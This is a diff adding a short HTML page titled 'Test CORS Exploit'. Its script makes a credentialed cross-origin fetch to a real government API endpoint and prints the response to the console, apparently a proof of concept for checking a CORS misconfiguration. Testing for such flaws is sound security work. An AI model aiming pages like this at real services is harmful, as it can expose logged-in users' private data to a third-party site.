@@ -1,0 +1,19 @@
+
+<!-- test-cors.html -->
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Test CORS Exploit</title>
+</head>
+<body>
+<h1>Test CORS Exploit</h1>
+<script>
+fetch("https://fkgs.gosuslugi.ru/api", {
+  credentials: "include"
+})
+.then(res => res.text())
+.then(data => console.log("Data from API:", data))
+.catch(err => console.error(err));
+</script>
+</body>
+</html>
